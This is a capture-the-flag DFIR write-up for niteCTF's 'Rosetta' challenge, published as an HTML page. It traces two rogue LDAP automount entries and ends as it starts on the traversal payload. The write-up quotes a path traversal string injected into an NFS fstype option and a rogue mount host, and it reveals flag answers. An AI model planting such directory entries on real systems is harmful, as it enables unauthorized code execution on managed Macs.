@@ -1,0 +1,562 @@
+---
+layout: null
+title: "Rosetta: A niteCTF DFIR Writeup"
+event: niteCTF
+category: DFIR
+---
+{% raw %}<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Rosetta: A niteCTF DFIR Writeup · Ugur Turgut</title>
+<link rel="icon" href="/avatar.jpg">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Cinzel:wght@500;700&family=EB+Garamond:ital,wght@0,400;0,600;1,400&family=IBM+Plex+Mono:wght@400;500&family=Noto+Sans+Egyptian+Hieroglyphs&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:light;--pap:#efe4cc;--pap2:#e6d7b6;--ink:#2a2219;--mute:#6b5d49;--stone:#27262b;--carve:#d8d1c2;--gold:#b8862f;--goldl:#e2bf72;--red:#9e3b26;--lapis:#1e4a73}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--pap);color:var(--ink);font:19px/1.65 "EB Garamond",Georgia,serif;overflow-x:clip;background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='300' height='300'><filter id='p'><feTurbulence type='fractalNoise' baseFrequency='.65' numOctaves='3'/><feColorMatrix values='0 0 0 0 .45  0 0 0 0 .35  0 0 0 0 .2  0 0 0 .07 0'/></filter><rect width='100%' height='100%' filter='url(%23p)'/></svg>")}
+pre,.scroll{overflow-x:auto}code{overflow-wrap:anywhere;font-family:"IBM Plex Mono",ui-monospace,monospace}html{scroll-padding-top:72px}a{color:var(--lapis)}
+.hg{font-family:"Noto Sans Egyptian Hieroglyphs",serif}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style></head><body>
+<style>
+.hero{padding:28px 16px 0}
+.slab{position:relative;max-width:1240px;margin:0 auto;background:var(--stone);color:#5c5a62;clip-path:polygon(0 7%,8% 0,21% 4%,37% 0,58% 3%,72% 0,87% 5%,100% 1%,100% 100%,0 100%);padding:clamp(40px,6vw,64px) clamp(16px,4vw,48px) clamp(28px,4vw,44px);box-shadow:inset 0 0 140px #000}
+.slab::before{content:"";position:absolute;inset:0;pointer-events:none;opacity:.35;mix-blend-mode:screen;background:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='400' height='400'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='.9' numOctaves='3'/><feColorMatrix values='0 0 0 0 .6  0 0 0 0 .58  0 0 0 0 .55  0 0 0 .55 0'/></filter><rect width='100%' height='100%' filter='url(%23n)'/></svg>")}
+.reg{position:relative;text-align:center;text-shadow:-1px -1px 0 #0b0b0d,1px 1px 0 #77757d}
+.r-h{font-size:clamp(24px,4vw,40px);letter-spacing:.15em;line-height:1.2;white-space:nowrap;overflow:hidden}
+.r-d{font:clamp(10px,1.25vw,14px)/1.75 "IBM Plex Mono",monospace;color:#58565d;overflow-wrap:anywhere}
+.r-g{font:700 clamp(15px,2.4vw,30px)/1.3 Cinzel,serif;letter-spacing:.14em;color:var(--goldl);text-shadow:-1px -1px 0 #3a2c10,1px 1px 0 #f3dca0,0 0 22px #c9a35a55}
+.cut{height:1px;background:#45434a;box-shadow:0 1px 0 #151417;margin:clamp(16px,2.4vw,26px) 6%}
+.title{max-width:860px;margin:0 auto;padding:40px 4px 8px;text-align:center}
+.title h1{margin:0;font:700 clamp(54px,10vw,104px)/1 Cinzel,serif;letter-spacing:.08em;color:var(--ink)}
+.title .sub{margin:10px 0 0;font:500 clamp(18px,2.4vw,24px)/1.3 Cinzel,serif;letter-spacing:.12em;color:var(--red)}
+.title p{max-width:none}
+.title .by{margin:8px 0 0;color:var(--mute);font-style:italic}
+</style>
+<header class="hero">
+<div class="slab" aria-label="A carved stone tablet in three bands: hieroglyphs, the directory entries, and the deciphered answers">
+<div class="reg r-h hg" aria-hidden="true">𓂀 𓋹 𓆣 𓁹 𓃭 𓅓 𓊖 𓇳 𓂋 𓈖 𓋴 𓄿 𓆑 𓎛 𓍯 𓀀</div>
+<div class="cut"></div>
+<div class="reg r-d">dn: automountKey=s.pierce,automountMapName=auto_home,dc=haldenbrook,dc=internal<br>automountInformation: -fstype=nfs/../../../home/k.novak/p,rw,soft,intr 192.168.72.100:/tmp<br>creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal · createTimestamp: 20261127083000Z</div>
+<div class="cut"></div>
+<div class="reg r-g" id="greek">M.ORTIZ · S.PIERCE · CVE-2026-84568 · 20261127083000Z</div>
+</div>
+<div class="title"><h1>Rosetta</h1><p class="sub">A niteCTF DFIR Writeup</p><p class="by">ugitugi · 14 December 2026</p></div>
+</header>
+<style>
+nav{display:flex;flex-wrap:wrap;justify-content:center;align-items:center;gap:4px 14px;padding:14px 16px;margin-top:18px;border-block:1px solid #b8862f66;background:#efe4ccee;z-index:5}
+nav a{font:500 16px/1.2 Cinzel,serif;letter-spacing:.08em;color:var(--ink);text-decoration:none;padding:10px 2px}
+nav a:hover,nav a:focus-visible{color:var(--red)}
+nav i{font-style:normal;color:var(--gold);font-size:14px}
+@media(min-width:900px){nav{position:sticky;top:0;backdrop-filter:blur(6px)}}
+</style>
+<nav><a href="/#writeups">← All writeups</a><i class="hg" aria-hidden="true">𓋹</i><a href="#challenge">Challenge</a><i class="hg" aria-hidden="true">𓋹</i><a href="#files">Files</a><i class="hg" aria-hidden="true">𓋹</i><a href="#tools">Tools</a><i class="hg" aria-hidden="true">𓋹</i><a href="#initial-triage">Initial Triage</a><i class="hg" aria-hidden="true">𓋹</i><a href="#questions">Questions</a><i class="hg" aria-hidden="true">𓋹</i><a href="#attack-chain-summary">Attack Chain Summary</a></nav>
+<style>
+main{max-width:860px;margin:0 auto;padding:8px 20px 80px}
+h2{font:700 clamp(30px,5vw,40px)/1.1 Cinzel,serif;letter-spacing:.06em;color:var(--red);text-align:center;margin:64px 0 4px}
+h2+.orn{display:flex;align-items:center;gap:14px;color:var(--gold);margin:0 0 26px;font-size:22px}
+h2+.orn::before,h2+.orn::after{content:"";flex:1;height:1px;background:linear-gradient(90deg,transparent,var(--gold))}
+h2+.orn::after{background:linear-gradient(270deg,transparent,var(--gold))}
+h3{font:600 clamp(21px,3vw,25px)/1.25 Cinzel,serif;letter-spacing:.04em;color:var(--lapis);margin:46px 0 12px}
+p,li{max-width:68ch}
+strong{color:#1a140d}
+:not(pre)>code{background:#e0d2b2;border:1px solid #cdb98f;color:#3a2a14;padding:0 5px;border-radius:3px;font-size:.8em}
+pre{position:relative;background:var(--stone);color:var(--carve);border-radius:3px;padding:18px 20px;font-size:13.5px;line-height:1.6;box-shadow:inset 0 0 40px #000,0 2px 0 #bfae8a}
+pre code{white-space:pre;overflow-wrap:normal;font-size:inherit}
+.copy{position:absolute;top:8px;right:8px;font:500 13px/1 Cinzel,serif;letter-spacing:.08em;background:#3a383f;color:var(--goldl);border:1px solid #b8862f88;border-radius:3px;padding:9px 11px;min-height:34px;cursor:pointer}
+.copy:hover,.copy:focus-visible{background:var(--gold);color:var(--stone);outline:none}
+blockquote{margin:0;padding:6px 0 6px 22px;border-left:2px solid var(--gold);font-style:italic;font-size:20px;color:#3d3123}
+table{border-collapse:collapse;width:100%;font-size:17px;margin:16px 0}
+th,td{border-bottom:1px solid #cdb98f;padding:8px 10px;text-align:left}
+th{font:500 15px/1.2 Cinzel,serif;letter-spacing:.06em;color:var(--mute)}
+details{background:var(--pap2);border:1px solid #cdb98f;border-radius:3px;margin:16px 0}
+summary{cursor:pointer;padding:14px 18px;font:500 16px/1.3 Cinzel,serif;letter-spacing:.05em;color:var(--lapis)}
+details pre{margin:0 12px 12px;max-height:540px}
+.cart{position:relative;display:flex;flex-wrap:wrap;align-items:center;gap:6px 14px;margin:24px 0;padding:14px 34px 14px 26px;border:2px solid var(--gold);border-radius:999px;background:#f6edd9;box-shadow:inset 0 0 0 4px #f6edd9,inset 0 0 0 5px #b8862f66}
+.cart::after{content:"";position:absolute;right:12px;top:18%;bottom:18%;width:3px;background:var(--gold);border-radius:2px}
+.cart .tag{font:700 13px/1 Cinzel,serif;letter-spacing:.14em;color:var(--red)}
+.cart p{margin:0}
+pre.flag{text-align:center;font-size:16px;color:var(--goldl);border:2px solid var(--gold);padding:22px 20px}
+.case{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px;margin:8px 0 26px}
+.case div{border-top:2px solid var(--gold);padding:10px 2px}
+.case b{display:block;font:500 13px/1 Cinzel,serif;letter-spacing:.1em;color:var(--mute)}
+.case span{font-size:22px;font-weight:600}
+footer{text-align:center;padding:30px 20px 56px;color:var(--mute)}
+footer .hg{display:block;color:var(--gold);font-size:26px;letter-spacing:.3em;margin-bottom:10px}
+footer p{max-width:none;margin:0;font-style:italic}
+</style>
+<main>
+<section><h2 id="challenge">Challenge</h2><div class="orn"><span class="hg">𓂀</span></div>
+<div class="case"><div><b>Name</b><span>Rosetta</span></div><div><b>Event</b><span>niteCTF</span></div><div><b>Category</b><span>DFIR</span></div><div><b>Author</b><span>pin3apple07</span></div></div>
+<p><strong>Description</strong></p>
+<blockquote>
+<p>Jonathan Whitfield, a senior systems administrator at Haldenbrook, reported to the SOC that his Mac had become unresponsive and several files appeared to be missing from his home directory. The SOC team immediately began triage. As part of the initial response, the team preserved exports from the organization's LDAP directory server along with a forensic image of Jonathan's Mac. All evidence has been provided to you for analysis.</p>
+</blockquote>
+<p>The challenge asks for five things, and together they make the flag.</p>
+<ul>
+<li>The account used to make the unauthorized changes</li>
+<li>The automount entry used for execution</li>
+<li>The CVE exploited</li>
+<li>The timestamp of the malicious entries</li>
+<li>The path traversal payload</li>
+</ul>
+<pre><code class="language-text">nite{username_automountKey_CVE-XXXX-XXXXX_timestamp_traversalpayload}
+</code></pre>
+</section>
+<section><h2 id="files">Files</h2><div class="orn"><span class="hg">𓂀</span></div>
+<ul>
+<li><code>rosetta.7z</code>, a password-protected 7-Zip archive of about 18 GB that holds the two pieces of evidence below</li>
+<li><code>evidence.E01</code>, an EnCase (EWF) forensic image of Jonathan's Mac</li>
+<li><code>ldap_logs/</code>, three LDIF exports from Haldenbrook's LDAP directory server</li>
+</ul>
+</section><section><h2 id="tools">Tools</h2><div class="orn"><span class="hg">𓂀</span></div>
+<ul>
+<li><strong>7-Zip</strong> (25.01) for extracting the archive</li>
+<li><strong>ls</strong>, <strong>file</strong> and <strong>cat</strong> for looking at the evidence</li>
+<li><strong>A web search</strong> for matching the attack to a CVE</li>
+</ul>
+</section><section><h2 id="initial-triage">Initial Triage</h2><div class="orn"><span class="hg">𓂀</span></div>
+<h3 id="step-1-looking-at-the-evidence">Step 1: Looking at the Evidence</h3>
+<p>The evidence came as one password-protected 7z archive of about 18 GB. After extracting it with 7-Zip and the challenge password, I checked what was inside.</p>
+<pre><code class="language-bash">ls -la
+file evidence.E01
+ls ldap_logs/
+</code></pre>
+<pre><code class="language-text">total 19585348
+drwxrwxr-x 1 ug1tug1 ug1tug1          42 Ara 13 03:35 .
+drwxrwxr-x 1 ug1tug1 ug1tug1          34 Ara 13 03:35 ..
+-rw-r--r-- 1 ug1tug1 ug1tug1 20055393557 Ara  9 21:12 evidence.E01
+drwxr-xr-x 1 ug1tug1 ug1tug1         144 Ara 10 00:00 ldap_logs
+
+evidence.E01: EWF/Expert Witness/EnCase image file format
+
+haldenbrook-autohome.ldif  haldenbrook-directory.ldif  haldenbrook-full.ldif
+</code></pre>
+<p>There are two pieces of evidence. <code>evidence.E01</code> is a 20 GB EnCase image of Jonathan's Mac, and <code>ldap_logs/</code> holds three exports from the company's LDAP server. LDAP is the directory a company uses to store its users, groups and shared settings, and Macs joined to it pull things like where each user's home folder lives from it. The exports are LDIF files, which are just plain text, so they're far quicker to read than a 20 GB disk image. I started there.</p>
+<h3 id="step-2-reading-the-automount-map">Step 2: Reading the Automount Map</h3>
+<p>The file names already hint at where to look. <code>autohome</code> refers to <code>auto_home</code>, the automount map that tells each Mac where to mount every user's home folder from. It's also the smallest of the three files.</p>
+<pre><code class="language-bash">cd ldap_logs
+ls -la
+cat haldenbrook-autohome.ldif
+</code></pre>
+<pre><code class="language-text">total 56
+drwxr-xr-x 1 ug1tug1 ug1tug1   144 Ara 10 00:00 .
+drwxrwxr-x 1 ug1tug1 ug1tug1    42 Ara 13 03:35 ..
+-rw-r--r-- 1 ug1tug1 ug1tug1 11642 Ara  9 22:02 haldenbrook-autohome.ldif
+-rw-r--r-- 1 ug1tug1 ug1tug1 11947 Ara  9 22:02 haldenbrook-directory.ldif
+-rw-r--r-- 1 ug1tug1 ug1tug1 28832 Ara  9 22:02 haldenbrook-full.ldif
+</code></pre>
+<details><summary>Full output of cat haldenbrook-autohome.ldif</summary>
+<pre><code>dn: automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automountMap
+automountMapName: auto_home
+structuralObjectClass: automountMap
+entryUUID: df8bb466-8463-1041-8527-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120200Z
+entryCSN: 20260415120200.829618Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120200Z
+entryDN: automountMapName=auto_home,dc=haldenbrook,dc=internal
+subschemaSubentry: cn=Subschema
+hasSubordinates: TRUE
+
+dn: automountKey=c.blake,automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automount
+automountKey: c.blake
+structuralObjectClass: automount
+entryUUID: 1e522d00-8690-1041-857b-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/c.bla
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=c.blake,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=d.hayes,automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automount
+automountKey: d.hayes
+structuralObjectClass: automount
+entryUUID: 1e528520-8690-1041-857c-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/d.hay
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=d.hayes,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=d.walsh,automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automount
+automountKey: d.walsh
+structuralObjectClass: automount
+entryUUID: 1e52d41c-8690-1041-857d-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/d.wal
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=d.walsh,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=k.novak,automountMapName=auto_home,dc=haldenbrook,dc=internal
+automountKey: k.novak
+automountInformation: -fstype=nfs,dev,rw,soft,intr 192.168.72.100:/export/c8x
+objectClass: automount
+structuralObjectClass: automount
+entryUUID: 74d020d6-883b-1041-90ab-43593a326ae5
+creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+createTimestamp: 20261127083000Z
+entryCSN: 20261127083000.000000Z#000000#000#000000
+modifiersName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+modifyTimestamp: 20261127083000Z
+entryDN: automountKey=k.novak,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=m.doyle,automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automount
+automountKey: m.doyle
+structuralObjectClass: automount
+entryUUID: 1e52edb2-8690-1041-857e-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/m.doy
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=m.doyle,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=m.ortiz,automountMapName=auto_home,dc=haldenbrook,dc=internal
+objectClass: automount
+automountKey: m.ortiz
+structuralObjectClass: automount
+entryUUID: 1e53103a-8690-1041-857f-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/m.ort
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=m.ortiz,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=f.turner,automountMapName=auto_home,dc=haldenbrook,dc=interna
+ l
+objectClass: automount
+automountKey: f.turner
+structuralObjectClass: automount
+entryUUID: 1e532570-8690-1041-8580-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/f.tur
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=f.turner,automountMapName=auto_home,dc=haldenbrook,dc=in
+ ternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=h.foster,automountMapName=auto_home,dc=haldenbrook,dc=interna
+ l
+objectClass: automount
+automountKey: h.foster
+structuralObjectClass: automount
+entryUUID: 1e533bb4-8690-1041-8581-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/h.fos
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=h.foster,automountMapName=auto_home,dc=haldenbrook,dc=in
+ ternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=m.carter,automountMapName=auto_home,dc=haldenbrook,dc=interna
+ l
+objectClass: automount
+automountKey: m.carter
+structuralObjectClass: automount
+entryUUID: 1e5357ac-8690-1041-8582-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/m.car
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=m.carter,automountMapName=auto_home,dc=haldenbrook,dc=in
+ ternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=s.pierce,automountMapName=auto_home,dc=haldenbrook,dc=interna
+ l
+automountKey: s.pierce
+automountInformation: -fstype=nfs/../../../home/k.novak/p,rw,soft,intr 192.168
+ .72.100:/tmp
+objectClass: automount
+structuralObjectClass: automount
+entryUUID: 74d0d314-883b-1041-90ac-43593a326ae5
+creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+createTimestamp: 20261127083000Z
+entryCSN: 20261127083000.000000Z#000000#000#000000
+modifiersName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+modifyTimestamp: 20261127083000Z
+entryDN: automountKey=s.pierce,automountMapName=auto_home,dc=haldenbrook,dc=in
+ ternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=g.tillman,automountMapName=auto_home,dc=haldenbrook,dc=intern
+ al
+objectClass: automount
+automountKey: g.tillman
+structuralObjectClass: automount
+entryUUID: 1e53700c-8690-1041-8583-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/g.til
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=g.tillman,automountMapName=auto_home,dc=haldenbrook,dc=i
+ nternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=r.coleman,automountMapName=auto_home,dc=haldenbrook,dc=intern
+ al
+objectClass: automount
+automountKey: r.coleman
+structuralObjectClass: automount
+entryUUID: 1e53827c-8690-1041-8584-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/r.col
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=r.coleman,automountMapName=auto_home,dc=haldenbrook,dc=i
+ nternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=r.simmons,automountMapName=auto_home,dc=haldenbrook,dc=intern
+ al
+objectClass: automount
+automountKey: r.simmons
+structuralObjectClass: automount
+entryUUID: 1e5395b4-8690-1041-8585-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/r.sim
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=r.simmons,automountMapName=auto_home,dc=haldenbrook,dc=i
+ nternal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=e.brantley,automountMapName=auto_home,dc=haldenbrook,dc=inter
+ nal
+objectClass: automount
+automountKey: e.brantley
+structuralObjectClass: automount
+entryUUID: 1e53a810-8690-1041-8586-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/e.bra
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=e.brantley,automountMapName=auto_home,dc=haldenbrook,dc=
+ internal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=l.mitchell,automountMapName=auto_home,dc=haldenbrook,dc=inter
+ nal
+objectClass: automount
+automountKey: l.mitchell
+structuralObjectClass: automount
+entryUUID: 1e53bb66-8690-1041-8587-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/l.mit
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=l.mitchell,automountMapName=auto_home,dc=haldenbrook,dc=
+ internal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=j.whitfield,automountMapName=auto_home,dc=haldenbrook,dc=inte
+ rnal
+objectClass: automount
+automountKey: j.whitfield
+structuralObjectClass: automount
+entryUUID: 1e53cdd6-8690-1041-8588-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/j.whi
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=j.whitfield,automountMapName=auto_home,dc=haldenbrook,dc
+ =internal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE
+
+dn: automountKey=t.castellano,automountMapName=auto_home,dc=haldenbrook,dc=int
+ ernal
+objectClass: automount
+automountKey: t.castellano
+structuralObjectClass: automount
+entryUUID: 1e53e1d6-8690-1041-8589-bf8cd74d15ae
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/t.cas
+entryCSN: 20260415120300.000000Z#000000#000#000000
+modifiersName: cn=admin,dc=haldenbrook,dc=internal
+modifyTimestamp: 20260415120300Z
+entryDN: automountKey=t.castellano,automountMapName=auto_home,dc=haldenbrook,d
+ c=internal
+subschemaSubentry: cn=Subschema
+hasSubordinates: FALSE</code></pre>
+</details>
+
+<p>Every normal entry looks the same. Each one is created by <code>cn=admin</code> on 15 April 2026 and points the user's home folder at the company file server, <code>192.168.72.2</code>. This is a normal entry for comparison.</p>
+<pre><code class="language-text">dn: automountKey=c.blake,automountMapName=auto_home,dc=haldenbrook,dc=internal
+automountKey: c.blake
+creatorsName: cn=admin,dc=haldenbrook,dc=internal
+createTimestamp: 20260415120300Z
+automountInformation: -fstype=nfs,rw,soft,intr 192.168.72.2:/export/home/c.bla
+</code></pre>
+<p>Two entries break that pattern, <code>k.novak</code> and <code>s.pierce</code>.</p>
+<pre><code class="language-text">dn: automountKey=k.novak,automountMapName=auto_home,dc=haldenbrook,dc=internal
+automountKey: k.novak
+automountInformation: -fstype=nfs,dev,rw,soft,intr 192.168.72.100:/export/c8x
+creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+createTimestamp: 20261127083000Z
+modifiersName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+modifyTimestamp: 20261127083000Z
+
+dn: automountKey=s.pierce,automountMapName=auto_home,dc=haldenbrook,dc=interna
+ l
+automountKey: s.pierce
+automountInformation: -fstype=nfs/../../../home/k.novak/p,rw,soft,intr 192.168
+ .72.100:/tmp
+creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+createTimestamp: 20261127083000Z
+modifiersName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+modifyTimestamp: 20261127083000Z
+</code></pre>
+<p>Four things made these two stand out.</p>
+<ul>
+<li>They were created by <code>uid=m.ortiz</code>, not by <code>cn=admin</code> like every other entry.</li>
+<li>They were created on 27 November 2026, seven months after the rest of the map.</li>
+<li>They point at <code>192.168.72.100</code> instead of the real file server, <code>192.168.72.2</code>.</li>
+<li>Their mount options are odd. <code>k.novak</code> adds a <code>dev</code> option, and <code>s.pierce</code> has <code>../</code> sequences stuffed into its file system type.</li>
+</ul>
+<p>The 20 GB Mac image wasn't needed for this part, because all five answers are in these two entries.</p>
+</section><section><h2 id="questions">Questions</h2><div class="orn"><span class="hg">𓂀</span></div>
+<h3 id="the-account-behind-the-unauthorized-changes">The Account Behind the Unauthorized Changes</h3>
+<p>Every LDAP entry records who created it and who last changed it, in <code>creatorsName</code> and <code>modifiersName</code>. For the two suspicious entries, both lines name the same account.</p>
+<pre><code class="language-text">creatorsName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+modifiersName: uid=m.ortiz,ou=People,dc=haldenbrook,dc=internal
+</code></pre>
+<p>The modifiers name isn't the admin but <code>uid=m.ortiz</code>. That's a normal staff account under <code>ou=People</code>, and it even has its own ordinary home folder entry in the same map, created by the admin like everyone else's. A regular user has no business writing to the company-wide automount map, so these are the unauthorized changes, and the flag wants the <code>uid</code> part.</p>
+<div class="cart"><span class="tag">Deciphered</span><p><strong>So the answer is</strong> <code>m.ortiz</code>.</p></div>
+<h3 id="the-timestamp-of-the-malicious-entries">The Timestamp of the Malicious Entries</h3>
+<p>The same two entries carry their creation and modification times.</p>
+<pre><code class="language-text">createTimestamp: 20261127083000Z
+modifyTimestamp: 20261127083000Z
+</code></pre>
+<p>LDAP stores times as <code>YYYYMMDDHHMMSSZ</code>, where the <code>Z</code> means UTC, so this is 27 November 2026 at 08:30:00 UTC. Both entries were created in the same second and never changed afterwards, which looks like a script pushing them in one go. The value is already in the format the flag asks for.</p>
+<div class="cart"><span class="tag">Deciphered</span><p><strong>So the answer is</strong> <code>20261127083000Z</code>.</p></div>
+<h3 id="the-path-traversal-payload">The Path Traversal Payload</h3>
+<p>With the name and the timestamp sorted, I looked at what the attack actually does, which is in the <code>automountInformation</code> line of each entry.</p>
+<pre><code class="language-text">-fstype=nfs,dev,rw,soft,intr 192.168.72.100:/export/c8x
+-fstype=nfs/../../../home/k.novak/p,rw,soft,intr 192.168
+ .72.100:/tmp
+</code></pre>
